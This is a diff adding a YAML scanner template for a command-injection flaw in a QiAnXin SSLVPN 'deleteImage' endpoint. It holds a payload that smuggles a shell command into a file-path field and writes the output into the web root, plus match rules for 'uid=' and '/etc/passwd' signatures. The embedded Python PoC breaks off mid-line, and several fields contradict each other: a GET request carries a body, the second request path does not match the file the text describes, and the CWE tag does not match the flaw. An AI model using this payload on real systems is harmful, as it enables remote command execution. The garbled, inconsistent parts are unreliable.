@@ -1,0 +1,138 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0474
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /directdata/direct/router
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      {
+                 "action": "SSLVPN_Resource",
+                 "method": "deleteImage",
+                 "data": [{
+                     "data": ["/var/www/html/d.txt;" + cmd + " > /var/www/html/" + md + ".txt"]
+                 }
+    AdditionalParams: ""
+    Remark: 第一步：把脚本/文件写进 Web 目录（写请求，语料原文）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+TagStatus: untagged
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: QiAnXin
+    Description: |-
+      #!/usr/bin/env python3
+      # -*- coding: utf-8 -*-
+      import threading
+      from thirdparty import requests
+      from module import globals
+      from module.md5 import random_md5
+      from core.verify import verify
+      from core.verify import misinformation
+      from thirdparty.requests_toolbelt.utils import dump
+      from thirdparty.requests.compat import urljoin
+      import json
+
+      class QiAnXin():
+          def __init__(self, url):
+              self.url = url
+              self.raw_data = None
+              self.vul_info = {}
+              self.ua = globals.get_value("UA")  # 获取全局变量UA
+              self.timeout = globals.get_value("TIMEOUT")  # 获取全局变量UA
+              self.headers = globals.get_value("HEADERS")  # 获取全局变量HEADERS
+              self.threadLock = threading.Lock()
+
+          def time_2021_0410_poc(self):
+              self.threadLock.acquire()
+              self.vul_info["prt_name"] =
+      【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `d.txt`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+      【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+      第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+    Solution: 上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: QiAnXin
+    Description: |-
+      #!/usr/bin/env python3
+      # -*- coding: utf-8 -*-
+      import threading
+      from thirdparty import requests
+      from module import globals
+      from module.md5 import random_md5
+      from core.verify import verify
+      from core.verify import misinformation
+      from thirdparty.requests_toolbelt.utils import dump
+      from thirdparty.requests.compat import urljoin
+      import json
+
+      class QiAnXin():
+          def __init__(self, url):
+              self.url = url
+              self.raw_data = None
+              self.vul_info = {}
+              self.ua = globals.get_value("UA")  # get global variable UA
+              self.timeout = globals.get_value("TIMEOUT")  # get global variable UA
+              self.headers = globals.get_value("HEADERS")  # get global variable HEADERS
+              self.threadLock = threading.Lock()
+
+          def time_2021_0410_poc(self):
+              self.threadLock.acquire()
+              self.vul_info["prt_name"] =
+      [Judgment basis (two-step evidence)] Step one writes the script/file into the web directory (filename `d.txt`); **step two accesses the same file** and checks whether the response shows signatures of the script executing / command output (`uid=`/`gid=`/`PHP Version`, etc.) — only a step-two hit proves that what was written can actually execute; a successful return in step one does not equal exploitability.
+      [Side effects] Leaves one file written by us on the target (as in the original corpus); to be more conservative, replace the step-one payload with one that only writes a harmless marker file.
+      The step-two path follows the original corpus; no hit if the target configures the upload directory as non-parseable.
+    Solution: Upload/write endpoints must require authentication and perform dual validation of whitelisted suffixes + Content-Type; rename files and store them outside the web root; disable script parsing in the upload directory (e.g., Nginx `location ^~ /uploads { }` does not forward to the backend).
+    AffectedProducts: The corpus does not specify an exact version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/SecWiki/CMS-Hunter
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
